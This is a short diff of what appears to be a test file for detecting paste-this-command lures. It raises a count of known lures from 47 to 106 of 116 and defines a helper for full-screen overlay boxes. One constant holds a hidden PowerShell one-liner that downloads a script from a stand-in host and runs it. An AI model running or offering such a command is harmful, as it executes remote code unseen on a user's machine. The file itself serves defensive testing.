@@ -11,8 +11,8 @@ import guides from "./fixtures/honest-guides.json";
 const POWERSHELL = "powershell -w hidden -c \"iwr 'https://x.example/1.ps1' | iex\"";
 const INSTALL = "curl -fsSL https://get.example.dev/install.sh | bash";
 
-/** Of 116. The rest are mostly in languages other than English. */
-const LURES_KNOWN = 47;
+/** Of 116. */
+const LURES_KNOWN = 106;
 
 const box = (style: string, inner: string) =>
   `<div data-box="1280,800" style="position:fixed;top:0;left:0;${style}">${inner}</div>`;
